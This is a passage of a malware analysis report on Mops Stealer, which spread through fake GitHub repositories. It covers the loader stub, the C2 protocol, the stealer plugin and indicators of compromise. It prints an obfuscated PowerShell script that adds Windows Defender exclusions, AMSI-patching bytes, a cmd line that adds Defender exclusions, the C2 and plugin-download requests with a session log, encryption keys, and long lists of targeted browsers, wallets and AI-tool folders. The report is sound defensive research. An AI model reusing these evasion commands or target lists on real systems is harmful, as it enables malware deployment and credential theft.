-Another unusual aspect, also shown in this screenshot, is that the malware uses local environment variables to control many of its operations. This is typically found within malware that is still in development, as the coder would use environment variables to test various portions of code and to tell the malware not to infect the machine it’s being developed on. Here, the malware has a function that we’ve named env_var_present() that looks up a decrypted string and alters its execution based on its existence. Additionally, if the environment variable PE_STUB_DEBUG exists, the malware will write to a log file pe_stub_spawn.log as it executes.
-
-The full list of environment variables is in the appendix. Notably, there was a typo in one stored value for PE_STUB_TrY_REsO\IGE, a garbled value for PE_STUB_TRY_RESOURCE.
-
-These environment variables, and other strings, are encrypted within the binary by simply XORing each value with the byte value 0xA7. Its use is not consistent, with many notable strings kept in plaintext alongside the encrypted ones, as shown in the hex output below where decrypted strings are shown in orange.
-
-Preparing for successful execution, the stub will request user administrative privileges and build a PowerShell script that adds the malware’s expected path locations to the Excluded Folders list (-ExclusionPath) and adds the expected process names to the Excluded Process list (-ExclusionProcess).
-
-This script is created on the fly with random values, with an example shown below. The character-encoded values resolve to Add-MpPreference and Set-MpPreference.
-
-$ErrorActionPreference='Continue' try{Import-Module Defender -ErrorAction SilentlyContinue}catch{} if(-not ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)) { exit 3 } Start-Sleep -Seconds 2 $v195891f911=-join([char]65,[char]100,[char]100,[char]45,[char]77,[char]112,[char]80,[char]114,[char]101,[char]102,[char]101,[char]114,[char]101,[char]110,[char]99,[char]101) $vcac48fc822=-join([char]83,[char]101,[char]116,[char]45,[char]77,[char]112,[char]80,[char]114,[char]101,[char]102,[char]101,[char]114,[char]101,[char]110,[char]99,[char]101) $v232b123f31=@( 'C:\Users\victim\Downloads', 'C:\Users\victim\AppData\Local\Temp', 'C:\Users\victim\AppData\Local\Temp\pkgcache_8f2a' ) foreach($i in $v232b123f31){try{& $v195891f911 -ExclusionPath $i -ErrorAction Continue}catch{}} try{$__g=@((Get-MpPreference).ExclusionPath); $__hit=$false; foreach($__i in $v232b123f31){foreach($__e in $__g){if($__e -and $__i -and ($__e -ieq $__i -or $__e -like ($__i.TrimEnd('\\')+'*'))){$__hit=$true;break}}; if($__hit){break}}; if(-not $__hit){exit 4}}catch{exit 5} $v8cac48fc41=@( 'C:\Users\victim\AppData\Local\Temp\pkgcache_8f2a\Application.exe' ) foreach($i in $v8cac48fc41){try{& $v195891f911 -ExclusionProcess $i -ErrorAction Continue}catch{}} exit 0
-
-Finally, the executable decrypts its payload in several steps. The decryption keys are stored in a 128-byte header hidden in the 6.8 MB of junk data at the end of the file. The stub scans this junk data backwards one byte at a time. At each position it reads three 4-byte numbers from byte offsets 32 to 43 of the candidate header and runs two checks on them, as shown in the code below:
-
-In this sample the header sits at file offset 0x23CCF6, buried in the filler. Because it is found by search, the builder can place it anywhere, preventing analysis tools from finding it at fixed offsets.
-
-This configuration provides the decryption keys and payload size needed to extract the final payload. The AES key and nonce in the header are masked by XORing them with bytes from the start of the header. XORing them again recovers the real values. A flag in the header indicates that the encrypted payload is stored in a resource named MRNKV (ID 34576), not in the overlay. The stub uses only the first 623,349 bytes of that resource. The rest of the resource, and all of the overlay except the header, is junk.
-
-The images below show how a small chunk of data can hide within a large span of seemingly junk data, as well as what the data looks like once decrypted.
-
-With these values recovered, the stub decrypts the payload in two layers. The malware will use Windows' built-in bcrypt.dll to find decryption functions related to AES-256-GCM. The second layer is an XOR keystream. The stub hashes the header's first 32 bytes with FNV-1a and uses the result to seed a simple pseudo-random generator built from standard XOR shift and linear congruential generator (LCG) steps, identified by the use of 0x5851f42d4c957f2d.
-
-With the actual malware decrypted, the stub can launch it in multiple ways. The default is a simple installation where it is saved as Application.exe in one of multiple folder locations under %LocalAppData%, %Temp%, or %ProgramData% that start with one of the following strings: pkgcache_, appdata_, localapp_ or pkg_.
-
-If the file can’t be written, or the stub detects that Windows Defender has blocked the file write, the stub will inject the payload into memory for execution. This is done by running the stub a second time, suspending the process and hollowing out space to store the decrypted payload.
-
-One unusual feature is a function that checks if the running process is a WinUI or a Qt binary. It also checks the process for the presence of windows.dll, libssl, and AyuGram (a modified, unofficial fork of the Telegram client). These do not apply to this particular stub, which suggests that this shared code is used in multiple campaigns.
-
-Mops Stealer Loader #
-
-File Name : payload_resource.exe File Size : 623,349 MD5 : 30b2e4bf1ebd6a403710fc6302d17a2f SHA1 : 1159ebd88c5f01ded940904ab1e9c43a2ed9552a SHA256 : 9cfbc29f6d8e2487da7a477186963b8c1074b506e1251902c00b87f027af6b3a Magic : PE32+ executable for MS Windows 6.00 (GUI), x86-64, 10 sections Import Hash : 694a10f92efdb5ba9c32ad08fff67a41 Compiled Time : Tue Nov 24 15:08:27 2026 UTC PE Sections (10): Name Size SHA256 .text 495,616 a9ed9e37053c1170796980bc8a8e805c4eb2662bfab9d2164f1b8bb512523266 .rdata 12,288 4bcb674ad64f9eeadc767459a759005575acdbfa943693c3e151b6f0b182bb13 .data 512 b22f0afdf1882cafcd799443a8a8d32a769e87a7e42bc85feb8d6d78da621791 .pdata 5,120 51ce526f8ed32d2cbf78738416902f281a50f9c67816935009370e69d7ca4355 .00cfg 512 d5eedac4f79eaf3af848a6707d50201b2df93faaac1a4d5c6c01d6f67265bceb .CRT 512 076a27c79e5ace2a3d47f9dd2e83e4ff6ea8872b3c2218f66c92b89b55f36560 .strenc 512 b878563fb03cd45b3ab3e55ce3f91f83fe8b170cd861ee7932bfcc49802183c7 .tls 5,120 5779bfc6ddbe8348f1cccbad54af4f2295cd08efad4f725b97fd515b3a64dce6 .rsrc 1,024 3e9dcd43ff7965f9fdbf5da6af4c78cf7e52a1e9c527b5d59f0294b011b1d51c .reloc 1,024 77e6c6339bcc95c02cbce2f4f7b2f6ee3396d24f5f28839813f31e14c33c7d2a + 0x7fc00 100,085 e5c2b7ca9a05c03517e876ad08f0a10dbfef8344cf9f3eb8ca842864d0702b6c Version Info : 0409 (English - United States) / 04b0 (Unicode (UTF-16LE)) CompanyName : MS Windows Platform FileDescription : Operating System Service Module FileVersion : 10.7.27952.868 InternalName : sihost OriginalFilename : sihost.exe ProductName : Windows Update Helper ProductVersion : 10.7.27952.868
-
-The final result is a decrypted binary for a malware loader that is either saved to the hard drive, with the metadata above, or injected into memory. This particular binary is a loader for Mops Stealer, acting as a remote-controller with a plugin system. It contains no information stealing code itself but instead relies upon plugins that it downloads during runtime.
-
-Before collecting personal information, the malware first performs extensive checks to avoid automated analysis and detections.
-
-Anti-Virtual Machine (VM) Checks #
-
-The loader will first check for the connected monitor’s refresh rate, using EnumDisplaySettings(), to ensure it’s greater than 50 Hz. Virtual machines typically respond with 0 or other small values.
-
-It will then check for device drivers typically used by virtual machines. If any of these drivers are found running, the malware will immediately exit: VBoxMouse, VBoxGuest, VBoxSF, VBoxVideo, vmmouse, vmhgfs, vm3dmp, vmci, vmxnet, qemupciserial, qemupcivideo, qemupci, prl_boot, prl_eth, prl_fs, prl_memdev, prl_usb_mouse, xen, xenfilt, xenvbd, or vboxdrv.
-
-This is followed by a check for existing device objects \\.\VBoxMiniRdrDN, \\.\HGFS, or \\.\prl_usb_mouse , which are also all used by virtual machine environments.
-
-The malware then checks the _cpuid() against a set of explicit values expected for virtual machines: KVMKVMKVM, VMware, XenVM, prl hyperv, VBox, and QEMU. The malware then performs a comparison for another set of values within any _cpuid() value. These values are: KVM, VMware, Xen, prl, VBox, Hyper, Broadwell, and EPYC.
-
-It will check the graphics capabilities of the system using an uncommon method of querying the Windows Direct3D APIs (Direct3DCreate9(0x20)) for graphics adapter names. It will detect a VM if any explicitly are Microsoft Basic Render Driver, VMware SVGA II, VMware SVGA 3D, VirtualBox Graphics Adapter, VirtualBox WDDM, QXL, Virtio GPU, Hyper-V Video, Parallels Display Adapter, Parallels Display Adapter (WDDM), Citrix Indirect Display Adapter, Standard VGA Graphics Adapter, or anyrun GPU. Additionally, if any adapter contains these terms it will also flag as a VM: VMware, VirtualBox, QXL, Virtio, Hyper-V, Parallels, Citrix, or anyrun.
-
-Finally, it will perform another _cpuid() check and look for any CPU description that contains the terms Broadwell or G6900. The callout to the Intel G6900 is extremely unusual as this is a physical CPU, and is typically found in low-end computers. It is likely that the malware author wanted to avoid automated analysis using cheap, bare-metal computers, or that the author was avoiding infecting their own system.
-
-Anti-Analysis Checks #
-
-While the preceding checks help to prevent detection from within a virtualized or sandbox environment, they don’t stop someone from manually analyzing the code. To slow down this form of analysis, the loader uses a combination of opaque predicates, Mixed Boolean-Arithmetic (MBA) and potentially an Obfuscator-LLVM (Low Level Virtual Machine), or OLLVM, implementation.
-
-OLLVM is a free, open-source add-on for some compilers that adds complexity, fake logic and redundant code paths during compilation. When combined with opaque predicates, these additions make human analysis extremely difficult. With an opaque predicate, a simple set of instructions is divided up with a confusing set of logic checks. The code performs technical algorithms that will always result in a predefined result and path. For instance, before opening a file the code adds a large logic check to decide whether to open it or not. The math is always True, but an analyst who cannot perform the math on the spot has to weigh both options. Add to this Mixed Boolean-Arithmetic, where simple math equations are given extra layers of complexity through large values and unnecessary steps, and you can effectively prevent casual reading of the code, as shown below.
-
-Additionally, more obfuscation is found in how string values are stored. The malware loads its initial configuration settings from internal values that are encrypted using an extensive, multi-stage routine of bitwise rotations and XORing, using the functions shown below. Additionally, each individual string has its own string decryption function, varying only by the expected byte length. For example, str_decrypt() below that decrypts C:\ProgramData\Windows\Microsoft\RuntimeBroker.exe is hardcoded for 51 bytes. There are also separate routines for returning a string and for a decimal number, resulting in hundreds of functions across the various samples just for reading stored values.
-
-In addition, the loader’s core set of strings used for C2 communication is encrypted differently. These values are encrypted with AES-128-CTR with a hardcoded key of 3251aa5755006963048b3806fe31d71d and with each string having its own nonce value. Adding to this complexity, many strings are stored as integer values, such as the three in the screenshot below:
-
-Installation #
-
-Before starting its main functions, the malware will create and compare against a mutex of Global\RuntimeBrokerAds, which prevents it from running more than once.
-
-It then installs itself as C:\ProgramData\Windows\Microsoft\RuntimeBroker.exe, sets its file attributes to Hidden and System, and launches the copy while terminating itself.
-
-While we did not see these functions executed, the malware has the ability to create multiple scheduled tasks, each running the same malware executable file.
-
-With the strings decrypted and the functions analyzed, we see these scheduled tasks referenced in the table below:
-
-Task name
-
-Task folder (task_path)
-
-Trigger
-
-Delay / repetition
-
-SvcRestartTaskWindowsLogins
-
-\Microsoft\Windows\SoftwareProtectionPlatform
-
-Boot
-
-0-second delay
-
-ProgramDataUpdate
-
-\Microsoft\Windows\RegisterDeviceAccountChange
-
-Boot
-
-5-second delay (PT5S)
-
-ScheduledDef
-
-\Microsoft\Windows\EDP
-
-Boot
-
-15-second delay (PT15S)
-
-MicrosoftUpdaterMachineCore
-
-\Microsoft\Location
-
-Repeats every 30 minutes (PT30M)
-
-When the new copy runs, the malware will gain admin privileges using a known User Account Control (UAC) bypass by exploiting the CMSTPLUA COM interface. This allows the malware to run a new executable as admin without notifying the user, and is seen here as a call to CoGetObject() of Elevation:Administrator!new:{3E5FC7F9-9A51-4367-9063-A120244FBEC7}.
-
-In another form of privilege escalation, the malware will attempt to bypass Windows Antimalware Scan Interface (AMSI) controls, which block many PowerShell attacks. The malware hides this operation within a large amount of junk Mixed Boolean-Arithmetic (MBA) code, but it ultimately is reduced to the following operations that open the process memory and overwrite instructions in memory.
-
-1400464bf mov byte [rbp+0x1b6 {amsi_bypass_bytes2}], 0xc0 1400464c6 mov word [rbp+0x1b4 {amsi_bypass_bytes}], 0x3148 140047a62 mov r8, rdi {amsi_bypass_bytes} 140047a65 mov r9, rsi 140047a68 mov qword [rsp+0x20], r10 {var_3a8} 140047a6d call qword [rel WriteProcessMemory]
-
-More specifically, this code overwrites the first three bytes of AmsiOpenSession in its own memory with 48 31 C0 (xor rax, rax). When AMSI attempts to scan a new PowerShell command, it will fail open and the command will continue to run.
-
-Not stopping there, the malware will then modify Windows Defender settings again, creating an exclusion path for itself and using Group Policy’s command line tool to force the update. This is done by creating a thread that simply runs the following command line:
-
-cmd.exe /C powershell -Command "Add-MpPreference -ExclusionPath 'C:\ProgramData\Windows\Microsoft','C:\ProgramData\Microsoft\Windows'" && gpupdate /force
-
-C2 Communications #
-
-The primary component of the Mops Stealer loader does not itself find and steal data, but runs a modular C2 framework that allows it to receive plugins. These plugins are only available via download and are not contained within the malware itself, giving the ability for two infections to perform vastly different operations. This allows for a single attack executable to change operations and collect varying information based upon the victim’s system or network.
-
-On startup, the malware will decrypt configuration settings hardcoded within it, which include the C2 communication settings, as shown below, but has the option of overriding these.
-
-Once the malware is ready to operate, it first determines whether a different C2 host has already been saved on the victim’s system by querying the registry for HKCU\Software\Microsoft\EventSystem. If not, it will use the hardcoded one. In this sample’s configuration that is moooooooooooops[.]cv. Within the code is a fallback to a set of procedurally generated domain names hosted at duckdns[.]org. It will construct an array of 64 variants of the words lav and ini to query and look for a valid host. The routine below creates these iterations, while also checking each against an internal blocklist that is created during execution.
-
-The actual connection is made to the host over TCP port 406, a value hardcoded in the configuration. The loader will generate an HTTP WebSocket request using decrypted strings, similar to the request below. Besides the hostname, the rest of the content is hardcoded in the binary.
-
-GET / HTTP/1.1 Host: moooooooooooops[.]cv Upgrade: websocket Connection: Upgrade Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ== Sec-WebSocket-Version: 13
-
-The Sec-WebSocket-Key is always the same. It is the example value from the WebSocket specification, which legitimate clients should never use.
-
-On a valid handshake, the malware will switch to a custom communication protocol using strings decrypted at runtime. The malware follows the WebSocket protocol and sends data in cleartext with expected data masking. This connection starts with the string checkserver, the volume serial number of the system’s C: drive and a random set of 16 alphanumeric characters.
-
-The malware can send the following commands to the C2 server: checkserver, ready, pong, info, task_done . It can expect to receive: ping, getinfo, task.
-
-If the malware receives a getinfo, it will query for installed antivirus products using Windows Management Instrumentation (WMI) queries SELECT displayName FROM AntiVirusProduct and SELECT displayName FROM AntiSpywareProduct through Windows Management Instrumentation Query Language (WQL). It will also get the Windows version and current username, as well as respond with the campaign ID that is hardcoded into the binary.
-
-If the malware receives a task, it will load the respective plugin to perform its operation. When complete, the malware responds to the C2 with a task_done.
-
-Running a malicious plugin #
-
-When the malware receives a createtask request, it expects to load a Windows DLL and run a function from it. It will first check to see if the plugin has been saved locally by looking in the Windows Registry under HKCU\Software\WinRAR\Libs. The plugins will be named by their plugin name and version, and will look similar to the below:
-
-HKEY_CURRENT_USER\Software\WinRAR\Libs browser_a1b2c3_chunk_0 REG_BINARY 4D 5A 90 00 ... browser_a1b2c3_chunk_1 REG_BINARY ... browser_a1b2c3_chunk_2 REG_BINARY ... wallet_abcdef_chunk_0 REG_BINARY 4D 5A 90 00 ... wallet_abcdef_chunk_1 REG_BINARY ...
-
-If a plugin isn’t present, the loader downloads it in plaintext via an HTTP request over port 408. This request will look similar to:
-
-GET /task/<plugin> HTTP/1.1 Host: moooooooooooops[.]cv User-Agent: <value> Connection: close
-
-As the plugin is downloaded it’ll be stored as a registry key named <pluginName>_<pluginVersion>_tempchunk_<counter> until fully received, then renamed to a chunk key as seen above. The loader stores the plugin in registry values rather than writing it as a DLL file, then loads it into a process for execution.
-
-Once ready to run a plugin, the malware will run cmd.exe as a hidden, suspended process. It will then inject the plugin into the process using NtWriteVirtualMemory(), copy a remote loading stub, and then call the DLL export function designated by the C2 command.
-
-While emulating a non-malicious loader, we were able to make a connection to the C2 to see the flow of communication to download a plugin:
-
-[ 0.01s] connecting moooooooooooops[.]cv:406 [ 0.15s] TCP connected; remote ('192.162.199[.]167', 406) [ 0.15s] sending WebSocket upgrade request [ 0.15s] request: GET / HTTP/1.1 Host: moooooooooooops[.]cv Upgrade: websocket Connection: Upgrade Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ== Sec-WebSocket-Version: 13 [ 0.34s] handshake response headers: HTTP/1.1 101 Switching Protocols Upgrade: websocket Connection: Upgrade Sec-WebSocket-Accept: s3pPLMBiTxaQ9kYGzzhZRbK+xOo= [ 0.34s] WebSocket OPEN to moooooooooooops[.]cv (HTTP/1.1 101 Switching Protocols) [ 0.34s] --> SEND 'checkserver;28b28029;9zR5R3d428Aaibaf' [ 0.34s] --> SEND 'ready;28b28029;version;1.0.0' (28 payload bytes) [ 0.52s] <-- RECV 'jhkaloip' [ 0.68s] <-- RECV 'getinfo' [ 0.68s] --> SEND 'info;none;Windows 10 Pro;user;9223673814' [ 1.10s] <-- RECV 'task;createtask;Stealer;task_id;0skskm_v7ae;version;1.0.2' [ 1.10s] HTTP GET hxxp://moooooooooooops[.]cv:408/task/Stealer [ 2.76s] status: HTTP/1.1 200 OK (1120256 bytes decoded) [ 2.76s] saved plugin_Stealer_1.0.2.bin (1120256 bytes, MZ=True) [ 2.76s] <-- RECV 'task;createtask;Stealer;task_id;6i8cq2_27ad;version;1.0.2' [ 2.76s] <-- RECV 'task;createtask;hsUsgwgiyqwyudtwdtwytyi;task_id;k8z08v_kfmc;version;unknown' [ 2.76s] text: [ 2.76s] HTTP GET hxxp://moooooooooooops[.]cv:408/task/hsUsgwgiyqwyudtwdtwytyi [ 2.76s] request: [ 3.19s] status: HTTP/1.1 403 Forbidden
-
-Mops Stealer v3 Plugin #
-
-File Name : plugin_Stealer_1.0.2.bin File Size : 1,120,256 MD5 : b00b1b2755b69e3fe698e052db56b189 SHA1 : 8330c2b5890342a3d7a6b90ada3b151e9e8e2374 SHA256 : 83923ae73da008cd76e3691a1c69e8214651c9cf43e2eee556f6226ca7df751b Magic : PE32+ executable for MS Windows 6.00 (DLL), x86-64, 8 sections Import Hash : ec2911b0f43fdaaf9445e393e23df70c Compiled Time : Wed Nov 11 20:17:40 2026 UTC PE Sections (8) : Name Size SHA256 .text 882,176 249e546f7eab81d12b02a58aa2647600f942aa3065d4c0b5224677e56da8762e .rdata 192,512 7ab99f2399ce601ddfe24a3efcc4e9db9e86c0000128068d71cba0f11b628683 .data 8,192 5ab843c155abef949db19ddeda00f0ee57a4533e0d52d7e09124ee1f40376831 .pdata 31,232 7a8de231ab8c515318f1d3f92603f928a436e735751edbb8ccfb759634d52612 _RDATA 512 b7cef99305d6eb03c4a3aebecb2baeb041136423b6d095500ebdded293f5e86b .fptable 512 076a27c79e5ace2a3d47f9dd2e83e4ff6ea8872b3c2218f66c92b89b55f36560 .rsrc 512 4ba60b885809ebbc355eb9c1598b0415fe0be2ba159c91655ba5b7866aa91a3e .reloc 3,584 425166e057cec2ec443763d2a02831bc1398cfaa6cb2960499c86986f31f3a23
-
-The successful download of the plugin gave us access to the primary Mops Stealer code, self-described as Stealer v1.0.2. Unlike other code we’ve analyzed here, the plugin is straightforward with minimal obfuscation or encryption. Instead, it focuses on collecting and stealing as many high-value assets as it can from the victim’s system.
-
-The lack of string obfuscation made it easier to identify the capabilities of the plugin, and showed the self-naming of "Mops Stealer V3" within the code.
-
-During its execution, it checks if the mutex of its loader is running. If so, it’ll create a second mutex, Global\\StealerLib. It will then run a gauntlet of dozens of segregated functions, each targeting a specific type of data. It will continually add to an in-memory zip archive while also logging to a debug file at Applications/Debug/TimesExecutions.txt. Once collection is complete, the malware exfiltrates the collected data to a hardcoded host: 192.162.199[.]167 on TCP port 1488.
-
-Browser Login Data Theft
-
-Beyond targeting the User Data folders of dozens of Chromium-based browsers and applications, as well as other popular web browsers, Mops has a few extra tricks. While many infostealers will use SQLite, or SQL-based code, to query the browser databases, Mops will collect the entire databases as-is along with their decryption keys.
-
-Copying files from an open process like Chrome causes many issues for stealers, as they have to compete with an open file handle to read the files. Many stealers will simply terminate the Chrome process, but Mops takes a method from file wipers by accessing the volume directly (using DeviceIoControl() with FSCTL_GET_RETRIEVAL_POINTERS), manually retrieving the storage clusters, and reading the data directly from there.
-
-The malware additionally bypasses Chromium’s App-Bound Encryption, a protection designed to prevent infostealers from stealing user data. When targeting Chrome, Brave, Edge, or CocCoc, the malware will search for the running Windows process winlogon.exe, duplicate its process token, and then use that to impersonate a SYSTEM user.
-
-When stealing from Firefox, Mops Stealer takes another known but uncommon approach. It will attempt to load the C:\Program Files\Mozilla Firefox\nss3.dll library, making an assumption that the program is installed in the default location. It then uses this library’s own functions to iterate over encrypted usernames and passwords and decrypt them.
-
-Cryptocurrency Wallet Theft
-
-Wallet theft remains a priority for infostealers and Mops Stealer targets 59 distinct applications based upon their path location. Within the Windows user Application Data folder (%APPDATA%), the malware will look for files and folders such as Coinomi\Coinomi\wallets, com.liberty.jaxx\IndexedDB\file_0.indexeddb.leveldb, Daedalus Mainnet\Wallet-1.0, pertaining to existing, and even greatly outdated, applications for managing wallets. The full list of targeted folders is available in the appendix.
-
-Browser Extensions Theft
-
-Mops Stealer has extensive code to target and steal cryptocurrency wallets it finds on the system. These include 85 wallet-specific browser extensions, such as Coinbase, Trust Wallet and Rabby Wallet. While targeting browser extensions, it also searches for known password managers, such as LastPass and Dashlane, and two-factor authentication extensions such as Microsoft Authenticator. The full list of browser extensions targeted, with their IDs, is found in the appendix.
-
-Game Theft
-
-Many infostealers that target consumers, especially those spread through game-cheating discussion Discord servers or forums, target the victim’s gaming accounts. In prior years this was to target specific accounts on League of Legends or World of Warcraft. Now, malware can target actual game store accounts to gain access to hundreds of purchased games.
-
-The primary game store, Steam, is targeted by searching for its loginusers.vdf file and extracting usernames with a regular expression AccountName\\"\s+\\"([^\\"]+)\\ . This is followed by searching Steam’s local.vdf file for session tokens by using regular expression [a-fA-F0-9]{1000,1600}.
-
-The malware also copies saved credentials for Epic Games, Riot Games, Battle.Net and Rockstar Games Social Club. It collects saved games for Grand Theft Auto V. It will then collect cookies for Roblox logins and search for a wide variety of Minecraft clients, including unofficial cheat clients, which are documented in the appendix.
-
-One distinctive target was multiplayer games popular in Russian regions. The EXBO multiplayer game STALZONE is directly targeted as the malware will search running processes for ExboLauncher.exe. If found, it will scrape the process memory for GET /auth?state=false, and attempt to find the victim’s hardware ID via a regular expression [a-fA-F0-9]{8}-[a-fA-F0-9]{4}-[a-fA-F0-9]{4}-[a-fA-F0-9]{4}-[a-fA-F0-9]{12}. These strings and stored registry values are saved to a file for exfiltration, including the values for EXBO_AUTO_AUTH_TOKEN, EXBO_LOGIN, EXBO_SESSION, and EXBO_AUTO_AUTH. Additionally, it searches for saved accounts for GTA5RP, a Russian-language roleplay platform made up of private multiplayer servers for Grand Theft Auto V.
-
-Social Media Networks
-
-It is becoming more common for infostealers to search for Discord and Telegram accounts on victim systems. Mops Stealer extracts these files and also scans for less-common platforms such as Rakuten Viber, Pidgin, MicroSIP, Tox, and Psi/Psi+.
-
-One standout is that it will also target Telegram to find stored cryptocurrency wallets by searching for a Microsoft Edge WebView2 instance used by Telegram to retrieve web contents. Instead of parsing the contents for wallets or accounts, Mops Stealer will simply find and archive the entire instance.
-
-Developer and Administrative Accounts
-
-Generative AI accounts have become a standard target in supply chain malware attacks but are still relatively new targets for infostealers. Mops Stealer has implemented stealers for the big three AI families: Claude, Codex, and Gemini. The implementation is basic, but effective, as it simply extracts the entire %USERPROFILE%\.claude, %USERPROFILE%\.codex, and %USERPROFILE%\.gemini folders.
-
-The stealer will also target various network clients that may have stored server credentials. These include VPN clients such as OpenVPN, ProtonVPN, Surfshark, and Windscribe. The stealer will also search for ngrok, FileZilla, Cyberduck, AnyDesk, CyberDNS and DynDns. OBS Studio, a popular audio and video recording application, is also targeted.
-
-One notable target is DynDns accounts, for which the stealer finds a stored text file containing accounts and passwords. Instead of just retrieving the file, it will decrypt it with a publicly known XOR key of t6KzXhCh before collecting the credentials.
-
-Before sending off the final ZIP file to the attacker, the malware will include details about the local system, its installed software, running processes, and hardware characteristics. It will then search the user’s Documents, Desktop and AppData\Roaming folders for all files with the following extensions: .txt, .png, .jpeg, .jpg, .webp, .pdf, .doc, .docx.
-
-In the end, all of this data is compressed to a ZIP archive and transmitted in plaintext to the threat actor’s C2 site at 192.162.199[.]167. In all, a complete theft of a user’s most important assets within minutes of infecting themselves from just one of hundreds of malicious code repositories.
-
-Conclusion #
-
-In total we found at least 3,560 malicious repositories across more than 350 accounts and 220 lure families. There are likely many more as our scan saw only what GitHub was still serving on 25 November. The campaign relied upon scale and patience over any new exploit. The accounts were registered months in advance and left unused. Then, in under a day, they produced thousands of repositories that forked one another, starred one another's lures and ran hourly commits to look actively maintained. That is the main lesson: on GitHub, stars, forks and recent commits are not evidence that a project is real, because here all three were produced by the attacker within hours.
-
-The download had the same goal of looking trustworthy while staying hidden. The ZIP archive is protected by a password printed right beside the download link. Its only job is to keep automated scanners from seeing the executable inside, so any download that comes with its own password should be treated as hostile. The lures, Roblox scripts, game trainers, cracked software and emulators, target people who already expect to run an unsigned executable from a stranger. Mops Stealer makes the most of that one launch. Within minutes it takes browser credentials, crypto wallets, game store sessions, chat accounts, VPN and server logins, and the configuration folders of AI coding tools.
-
-At the time of publishing, GitHub has deleted the campaign accounts, and the payload ZIP archives no longer download. Mops Stealer itself keeps changing. In the last few months it has been delivered as a fake libcurl.dll, through fake AI coding skills, and now through a Rust stub behind game lures, while its C2 infrastructure has moved through several domains. We expect the operators to return with new accounts and new lures in the coming weeks and months.
-
-Indicators of compromise #
-
-Files
-
-Type
-
-Value
-
-SHA-256 (stub)
-
-548bf4f4baf538e7edab61afa5d56aa0e7fd1b55c23dae3b0670b1a9a66d6a53
-
-SHA-256 (loader)
-
-9cfbc29f6d8e2487da7a477186963b8c1074b506e1251902c00b87f027af6b3a
-
-SHA-256 (Stealer plugin v1.0.2)
-
-83923ae73da008cd76e3691a1c69e8214651c9cf43e2eee556f6226ca7df751b
-
-Network
-
-Type
-
-Value
-
-C2 domain
-
-moooooooooooops[.]cv
-
-C2 IP
-
-192.162.199[.]167
-
-Fallback domains
-
-64 domains matching (lav|ini){6}.duckdns[.]org
-
-Appendix A - Environment Variables for Stub Executable
-
-PE_STUB_DEBUG PE_STUB_TrY_REsO\IGE PE_STUB_KEEP_MOTW PE_STUB_ENABLE_INPROC PE_STUB_SKIP_INPROC PE_STUB_LOADPE_HOST PE_STUB_LOADPE_sELF PE_STUB_LOADPE_CWD PE_STUB_DISK_ONLY PE_STUB_SKIP_LOADPE PE_STUB_FORCE_LOADPE PE_STUB_BUNDLE_SIDE PE_STUB_DROP_HOST PE_STUB_DEFENDER_DROP_HOST_FIRST PE_STUB_DROP_LOCAL PE_STUB_DEFENDER_PATHS PE_STUB_DEFENDER_DROP_UAC PE_STUB_SPAWN PE_STUB_DROP_DELETE PE_STUB_DELETEPECL PE_STUB_DEFENDER_CLOUD_DEFER PE_STUB_DEFENDER_EXCL_MS PE_STUB_DEFENDER_PRELAUNCH_MS PE_STUB_DEFENDER_ENSURE_MS PE_STUB_DEFENDER_HOLD_MS PE_STUB_WAIT_CHILD PE_STUB_LOADPE_ALIVE_MS PE_STUB_ENABLE_LOADPE PE_STUB_FORCE_DISK PE_STUB_NO_EXCL PE_STUB_SPAWN_LOG
-
-Appendix B - Mops Stealer Plugin Targets #
-
-B.1 Web browsers
-
-The plugin's browser list contains 76 Chromium-based and 8 Gecko-based (Firefox-family) profile locations, relative to the user's AppData folders.
-
-Chromium-based
-
-\Google\Chrome\User Data \Google\Chrome SxS\User Data \Google\Chrome Beta\User Data \BraveSoftware\Brave-Browser\User Data \Microsoft\Edge\User Data \Chromium\User Data \Iridium\User Data \Comodo\Dragon\User Data \Epic Privacy Browser\User Data \Slimjet\User Data \UR Browser\User Data \URBrowser\User Data \Vivaldi\User Data \Yandex\YandexBrowser\User Data \CocCoc\Browser\User Data \Torch\User Data \360Browser\Browser\User Data \360ChromeX\User Data \360se6\User Data \Avast\Browser\User Data \AVG\Browser\User Data \Comodo\Chromodo\User Data \CentBrowser\User Data \CatalinaGroup\Citrio\User Data \Elements Browser\User Data \Uran\User Data \Colibri\User Data \QIP Surf\User Data \Sputnik\Sputnik\User Data \Nichrome\User Data \Blisk\User Data \Chedot\User Data \Coowon\User Data \Orbitum\User Data \Fenrir Inc\Sleipnir5\setting\modules\ChromiumViewer \Xvast\User Data \Mail.Ru\Atom\User Data \Amigo\User Data \CoolNovo\User Data \MapleStudio\ChromePlus\User Data \Mustang\User Data \Viasat\Browser\User Data \Maxthon\User Data \Swing\User Data \Baidu\Spark\User Data \Liebao\User Data \Suhba\User Data \Titan Browser\User Data \SRWare Iron\User Data \7Star\7Star\User Data \TorBro\User Data \Safer Technologies\Secure Browser\User Data \Lenovo\SLBrowser\User Data \Rockmelt\User Data \Twinkstar\User Data \Bromium\Secure Browser\User Data \CryptoTab Browser\User Data \SalamWeb\User Data \Superbird\User Data \UCBrowser\User Data \CCleaner Browser\User Data \Tencent\QQBrowser\User Data \QQBrowser\User Data \Naver\Naver Whale\User Data \GhostBrowser\User Data \Netbox\User Data \AcWebBrowser\User Data \Cometa\User Data \Go!\User Data \Insomniac Browser\User Data \GarenaPlus\User Data \Xpom\User Data \Opera Software\Opera Stable \Opera Software\Opera GX Stable \Opera Software\Opera Neon \Opera Software\Opera Crypto Developer
-
-Gecko-based
-
-\Falkon\Profiles \Mozilla\Firefox\Profiles \Waterfox\Profiles \K-Meleon\Profiles \Pale Moon\Profiles \Comodo\IceDragon\Profiles \LibreWolf\Profiles \Tor Browser\Browser\TorBrowser\Data\Browser\profile.default
-
-B.2 Desktop cryptocurrency wallets
-
-The plugin searches %APPDATA% for the following 59 wallet folders. Labels are the names the malware uses for each wallet.
-
-Wallet label
-
-Folder searched
-
-Armory
-
-Atomic
-
-atomic\Local Storage\leveldb
-
-Bytecoin
-
-bytecoin
-
-Coinomi
-
-Coinomi\Coinomi\wallets
-
-Jaxx
-
-com.liberty.jaxx\IndexedDB\file_0.indexeddb.leveldb
-
-Electrum
-
-Electrum\wallets
-
-Exodus
-
-Exodus\exodus.wallet
-
-Guarda
-
-Guarda\Local Storage\leveldb
-
-ZCash
-
-Zcash
-
-BitcoinCore
-
-Bitcoin\wallets
-
